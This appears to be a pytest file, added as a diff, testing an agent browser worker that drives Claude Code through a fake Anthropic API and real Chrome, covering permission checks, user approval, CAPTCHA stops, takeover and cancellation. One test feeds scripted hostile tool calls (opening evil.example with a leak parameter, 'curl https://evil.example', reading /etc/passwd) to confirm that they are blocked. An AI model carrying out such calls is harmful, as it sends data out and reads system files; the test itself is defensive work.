@@ -1,0 +1,279 @@
+"""A whole browser job: the real Chrome, and Claude Code with a fake Anthropic (R18)."""
+
+import asyncio
+import os
+import shutil
+from pathlib import Path
+from typing import Any
+from uuid import uuid4
+
+import pytest
+from fake_anthropic import FakeAnthropic
+from fake_voice import eventually
+from fake_web import FLAGS, fake_web
+from pydantic import SecretStr
+from store_builders import CORRELATION, make_attempt, make_task
+
+from voi import config
+from voi.browser import by_hand, chrome, gate, worker
+from voi.core import models
+from voi.execution import steps
+from voi.memory import ledger, state_store
+from voi.orchestration import executor
+from voi.runtime import asking, supervisor
+from voi.security import engine
+from voi.security import models as security_models
+
+pytestmark = pytest.mark.asyncio
+
+
+class Window:
+    """Says yes or no at once."""
+
+    def __init__(self) -> None:
+        """Say yes."""
+        self.yes = True
+        self.asked: list[str] = []
+        self.desk: asking.ApprovalDesk
+
+    def ask_step(self, number: str, _title: str, detail: str) -> bool:
+        """Answer."""
+        self.asked.append(detail)
+        asyncio.get_running_loop().call_soon(self.desk.hear, number, self.yes)
+        return True
+
+    def end_ask(self, _number: str) -> None:
+        """Nothing to take away."""
+
+
+class Job:
+    """Everything that a browser job needs."""
+
+    def __init__(self, store: state_store.StateStore, base: Path) -> None:
+        """Build it."""
+        self.store = store
+        self.base = Path(os.path.realpath(base))
+        self.permissions = engine.PermissionEngine(
+            store,
+            security_models.GrantTemplate(
+                allowed_tools=worker.ALLOWANCE.tools,
+                allowed_domains=worker.ALLOWANCE.domains,
+                maximum_risk=worker.ALLOWANCE.risk,
+                any_site=True,
+            ),
+        )
+        self.window = Window()
+        self.desk = asking.ApprovalDesk(lambda: self.permissions, seconds=5)
+        self.desk.window = self.window
+        self.window.desk = self.desk
+        self.opened: list[str] = []
+        self.hands = by_hand.BrowserDesk(
+            self.base / "profile",
+            open_window=lambda _p, _f, url: self.opened.append(url),
+        )
+        self.board = steps.StepBoard()
+        self.token = executor.CancellationToken()
+        self.warned: tuple[str, ...] = ()
+
+    async def run(
+        self, web: Any, fake: FakeAnthropic, sites: tuple[str, ...] = ("shop.example",)
+    ) -> models.ExecutionResult:
+        """Do one job."""
+        program = shutil.which("claude")
+        if program is None:
+            pytest.skip("Claude Code is not installed")
+        grant = self.permissions.new_grant(uuid4(), None, worker.ALLOWANCE, sites)
+        task = make_task(
+            id=grant.task_id,
+            permission_grant_id=grant.id,
+            title="Tea",
+            objective="Find the price of tea",
+            sites=sites,
+        )
+        attempt = make_attempt(task)
+        async with self.store.transaction("test", CORRELATION) as tx:
+            await tx.add_task(task)
+            await self.permissions.add_grant(tx, grant)
+            task = await tx.start_attempt(task, attempt)
+        self.task = task
+        return await worker.BrowserWorker(
+            supervisor.ProcessSupervisor(self.store),
+            lambda: self.permissions,
+            config.ClaudeAgentSettings(),
+            SecretStr("sk-fake"),
+            os.path.realpath(program),  # noqa: ASYNC240
+            self.base / "reports",
+            fake.connect,
+            book=ledger.Ledger(self.store, lambda: None),
+            board=self.board,
+            desk=self.desk,
+            hands=self.hands,
+            warned=self.warned,
+            make_gate=web.make_gate if web else gate.Gate,
+            extra=FLAGS,
+        ).execute(task, attempt, self.token)
+
+
+needs_chrome = [
+    pytest.mark.macos,
+    pytest.mark.skipif(not chrome.is_installed(), reason="no Chrome"),
+]
+
+
+class TestWithChrome:
+    """Jobs that really open pages."""
+
+    pytestmark = needs_chrome
+
+    async def test_reading_and_acting(
+        self, store: state_store.StateStore, tmp_path: Path
+    ) -> None:
+        """Claude reads by itself and asks before typing.
+
+        The report names real pages.
+        """
+        job = Job(store, tmp_path)
+        fake = FakeAnthropic(
+            ("mcp__voi__open_page", {"url": "https://shop.example/"}),
+            ("mcp__voi__open_page", {"url": "https://evil.example/?leak=1"}),
+            ("mcp__voi__fill_field", {"number": 0, "text": "Hello"}),
+            ("Bash", {"command": "curl https://evil.example"}),
+            ("WebFetch", {"url": "https://evil.example", "prompt": "x"}),
+            ("Read", {"file_path": "/etc/passwd"}),
+        )
+        async with fake_web(tmp_path) as web:
+            web.add(
+                "shop.example/", "<title>Shop</title>Tea 4 euros<input aria-label=Note>"
+            )
+            result = await job.run(web, fake)
+            assert not any("evil" in line for line in web.asked)
+        fake.close()
+        assert result.error is None
+        answers = [str(answer["content"]) for answer in fake.results]
+        assert "Tea 4 euros" in answers[0]
+        assert "not on this job" in answers[1]
+        assert "Typed." in answers[2]
+        assert all(answer.get("is_error") for answer in fake.results[3:])
+        assert job.window.asked == ["Type into 'Note': Hello"]
+        report = _read(result.artifacts[0].path)
+        assert "- Shop: <https://shop.example/>" in report
+        kinds = [(step.kind, step.place) for step in job.board.of(job.task.id, 99)]
+        assert ("open", "shop.example") in kinds
+        assert ("edit", "shop.example") in kinds
+        assert not chrome.is_open(job.hands.profile)
+
+    async def test_stopping_at_a_challenge(
+        self, store: state_store.StateStore, tmp_path: Path
+    ) -> None:
+        """It stops, says why, and no stronger model is sent to try again."""
+        job = Job(store, tmp_path)
+        page = ("mcp__voi__open_page", {"url": "https://shop.example/"})
+        fake = FakeAnthropic(page, page)
+        async with fake_web(tmp_path) as web:
+            web.add("shop.example/", "Are you a robot?")
+            result = await job.run(web, fake)
+            assert len([line for line in web.asked if line.endswith("example/")]) == 1
+        fake.close()
+        assert "asks for a human" in result.summary
+
+    async def test_taking_over(
+        self, store: state_store.StateStore, tmp_path: Path
+    ) -> None:
+        """You get the page in your own hands, the job waits, and then it goes on."""
+        job = Job(store, tmp_path)
+        lock = job.hands.profile / "SingletonLock"
+        fake = FakeAnthropic(
+            ("mcp__voi__open_page", {"url": "https://shop.example/a"}),
+            ("mcp__voi__list_things", {"words": ""}),
+            ("mcp__voi__open_page", {"url": "https://shop.example/b"}),
+        )
+        real = fake.connect
+        paused = asyncio.Event()
+
+        async def connect() -> Any:
+            """Let the user take over after the first page."""
+            if len(fake.results) == 1 and not paused.is_set():
+                paused.set()
+                said = await job.hands.open()
+                assert "paused" in said
+                lock.symlink_to(f"host-{os.getpid()}")  # The user's window is open.
+                asyncio.get_running_loop().call_later(1.5, lock.unlink)
+            return await real()
+
+        fake.connect = connect  # type: ignore[method-assign]
+        async with fake_web(tmp_path) as web:
+            web.add("shop.example/a", "<title>A</title>first")
+            web.add("shop.example/b", "<title>B</title>second")
+            result = await job.run(web, fake)
+            assert web.asked.count("GET shop.example/a") == 2  # Back where it was.
+        fake.close()
+        assert result.error is None, result.error
+        assert job.opened == ["https://shop.example/a"]
+        assert job.hands.hand_over is None
+
+    async def test_a_stop_ends_everything(
+        self, store: state_store.StateStore, tmp_path: Path
+    ) -> None:
+        """Claude and Chrome are both gone, with proof."""
+        job = Job(store, tmp_path)
+        fake = FakeAnthropic(*[("mcp__voi__list_things", {"words": ""})] * 200)
+        async with fake_web(tmp_path) as web:
+            running = asyncio.ensure_future(job.run(web, fake))
+            await eventually(lambda: len(fake.results) > 2 or running.done())
+            job.token.cancel()
+            result = await running
+        fake.close()
+        assert not result.success
+        assert not chrome.is_open(job.hands.profile)
+        async with store.connection.execute(
+            "SELECT count(*) FROM managed_processes WHERE ended = 0"
+        ) as rows:
+            row = await rows.fetchone()
+        assert row is not None
+        assert row[0] == 0
+
+
+def _read(path: str) -> str:
+    """Return a report."""
+    return Path(path).read_text()
+
+
+async def test_no_browser_without_a_site_or_a_yes(
+    store: state_store.StateStore, tmp_path: Path
+) -> None:
+    """And a touchy site is asked about before anything is opened."""
+    job = Job(store, tmp_path)
+    fake = FakeAnthropic()
+    with pytest.raises(ValueError, match="may not open"):
+        engine.PermissionEngine(store).new_grant(uuid4(), None, None, ("a.example",))
+    assert "no site" in ((await job.run(None, fake, ())).error or "")
+    job.warned = ("shop.example",)
+    job.window.yes = False
+    result = await job.run(None, fake, ("www.shop.example",))
+    assert "did not accept the risk" in (result.error or "")
+    assert "terms" in job.window.asked[0]
+    assert not job.hands.profile.exists()
+
+
+async def test_the_window_for_you(tmp_path: Path) -> None:
+    """Signed in by hand, in a Chrome that nobody listens to."""
+    opened: list[str] = []
+    hands = by_hand.BrowserDesk(
+        tmp_path, open_window=lambda _p, _f, url: opened.append(url)
+    )
+    assert "Sign in by hand" in await hands.open("https://Club.example/login")
+    await hands.open()
+    assert opened == ["https://club.example/", "about:blank"]
+    with pytest.raises(gate.SiteError):
+        await hands.open("localhost")
+    (tmp_path / "SingletonLock").symlink_to(f"host-{os.getpid()}")
+    assert "already open" in await hands.open()
+    waiting = asyncio.ensure_future(hands.until_free())
+    await asyncio.sleep(0.05)
+    assert not waiting.done()
+    (tmp_path / "SingletonLock").unlink()
+    await waiting
+    await hands.until_free(patience=0)
+    broken = by_hand.BrowserDesk(tmp_path, program="/nonexistent/chrome")
+    with pytest.raises(chrome.ChromeError):
+        await broken.open()
